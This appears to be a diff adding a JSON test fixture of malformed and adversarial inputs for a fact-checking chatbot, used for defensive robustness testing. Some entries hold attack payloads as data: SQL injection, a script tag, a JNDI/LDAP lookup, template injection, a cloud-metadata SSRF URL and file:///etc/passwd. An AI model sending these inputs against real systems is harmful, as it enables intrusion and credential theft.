@@ -1,0 +1,417 @@
+[
+ {
+  "id": "mf-too-long",
+  "category": "malformed",
+  "persona": "troll sends 25,000 characters",
+  "needs_model": false,
+  "turns": [
+   {
+    "expect": {
+     "route": "app",
+     "case": "none",
+     "replies": 1,
+     "contain_app": [
+      "too long"
+     ],
+     "model_calls_max": 0
+    },
+    "gen": {
+     "repeat": "a ",
+     "times": 12500
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-just-over",
+  "category": "malformed",
+  "persona": "troll sends 20,001 characters",
+  "needs_model": false,
+  "turns": [
+   {
+    "expect": {
+     "route": "app",
+     "case": "none",
+     "replies": 1,
+     "contain_app": [
+      "too long"
+     ],
+     "model_calls_max": 0
+    },
+    "gen": {
+     "repeat": "x",
+     "times": 20001
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-at-limit",
+  "category": "malformed",
+  "persona": "troll sends a 19,780 character claim",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "max_len": 2300,
+     "model_input_contain": [
+      "Kenya has 47 counties"
+     ]
+    },
+    "gen": {
+     "repeat": "Kenya has 47 counties. ",
+     "times": 860
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-nul-bytes",
+  "category": "malformed",
+  "persona": "binary-looking input with NUL and control bytes",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "\u0000\u0001\u0002��\b Kenya has 47 counties"
+   }
+  ],
+  "note": "SQLite stores NUL; PostgreSQL text and JSONB reject it. Re-test on PostgreSQL."
+ },
+ {
+  "id": "mf-rtl-override",
+  "category": "malformed",
+  "persona": "right-to-left override characters",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "‮Kenya has 47 counties‬ and 290 constituencies"
+   }
+  ]
+ },
+ {
+  "id": "mf-zero-width",
+  "category": "malformed",
+  "persona": "zero-width characters inside words",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "Ken​ya has 47 co​unties and 290 constit​uencies"
+   }
+  ]
+ },
+ {
+  "id": "mf-punctuation",
+  "category": "malformed",
+  "persona": "only punctuation",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "state": "IDLE",
+     "not_contain": [
+      "Here.s the claims? I understood|Here are the claims I understood"
+     ]
+    },
+    "text": "?????!!!!!....."
+   }
+  ]
+ },
+ {
+  "id": "mf-sql",
+  "category": "malformed",
+  "persona": "SQL injection string",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "state": "IDLE",
+     "not_contain": [
+      "Here.s the claims? I understood|Here are the claims I understood"
+     ]
+    },
+    "text": "'; DROP TABLE investigations; --"
+   }
+  ]
+ },
+ {
+  "id": "mf-html",
+  "category": "malformed",
+  "persona": "HTML and script tags",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      {
+       "re": "<script",
+       "sev": "P2",
+       "dim": "leak"
+      }
+     ]
+    },
+    "text": "<script>alert(1)</script> Kenya has 47 counties and 290 constituencies"
+   }
+  ]
+ },
+ {
+  "id": "mf-format-string",
+  "category": "malformed",
+  "persona": "format string and template syntax",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      {
+       "re": "\\b49\\b",
+       "sev": "P2",
+       "dim": "leak"
+      }
+     ]
+    },
+    "text": "%s %d {0} {{}} ${jndi:ldap://x.test/a} {{7*7}}"
+   }
+  ]
+ },
+ {
+  "id": "mf-json-blob",
+  "category": "malformed",
+  "persona": "JSON blob",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "state": "IDLE"
+    },
+    "text": "{\"a\":[1,2,3],\"b\":{\"c\":null}}"
+   }
+  ]
+ },
+ {
+  "id": "mf-emoji-wall",
+  "category": "malformed",
+  "persona": "5,000 emoji",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      "Here.s the claims? I understood|Here are the claims I understood"
+     ]
+    },
+    "gen": {
+     "repeat": "😀",
+     "times": 5000
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-one-long-word",
+  "category": "malformed",
+  "persona": "one 8,000 character word without spaces",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      "Here.s the claims? I understood|Here are the claims I understood"
+     ]
+    },
+    "gen": {
+     "repeat": "a",
+     "times": 8000
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-chinese",
+  "category": "malformed",
+  "persona": "message in Chinese",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "肯尼亚有47个郡吗？"
+   }
+  ]
+ },
+ {
+  "id": "mf-arabic",
+  "category": "malformed",
+  "persona": "message in Arabic",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "هل صحيح أن كينيا لديها 47 مقاطعة؟"
+   }
+  ]
+ },
+ {
+  "id": "mf-many-urls",
+  "category": "malformed",
+  "persona": "200 links in one message",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "max_len": 2300
+    },
+    "gen": {
+     "repeat": "http://a.test/1 ",
+     "times": 200
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-url-credentials",
+  "category": "malformed",
+  "persona": "link with embedded credentials",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "intent": [
+      "INVESTIGATION_REQUEST"
+     ],
+     "not_contain": [
+      "Here.s the claims? I understood|Here are the claims I understood"
+     ],
+     "contain_app": [
+      "link doesn.?t look valid"
+     ]
+    },
+    "text": "http://user:pass@evil.test/x",
+    "stub": {
+     "intent": "INVESTIGATION_REQUEST",
+     "reply": "ok",
+     "claims": [
+      {
+       "text": "http://user:pass@evil.test/x",
+       "claim_type": "CHECKABLE_EVENT"
+      }
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "mf-ssrf-url",
+  "category": "malformed",
+  "persona": "link to a cloud metadata address",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      {
+       "re": "AccessKeyId|SecretAccessKey",
+       "sev": "P0",
+       "dim": "leak"
+      }
+     ]
+    },
+    "text": "Check http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+   }
+  ],
+  "note": "The worker fetches links after confirmation; this harness cannot exercise that."
+ },
+ {
+  "id": "mf-file-url",
+  "category": "malformed",
+  "persona": "link with a file scheme",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1,
+     "not_contain": [
+      {
+       "re": "root:x:0",
+       "sev": "P0",
+       "dim": "leak"
+      }
+     ]
+    },
+    "text": "file:///etc/passwd"
+   }
+  ]
+ },
+ {
+  "id": "mf-mixed-newlines",
+  "category": "malformed",
+  "persona": "windows newlines and tabs",
+  "needs_model": true,
+  "turns": [
+   {
+    "expect": {
+     "route": "model",
+     "case": "none",
+     "replies": 1
+    },
+    "text": "Kenya\r\nhas\t47\r\ncounties and 290 constituencies.\r\n"
+   }
+  ]
+ }
+]
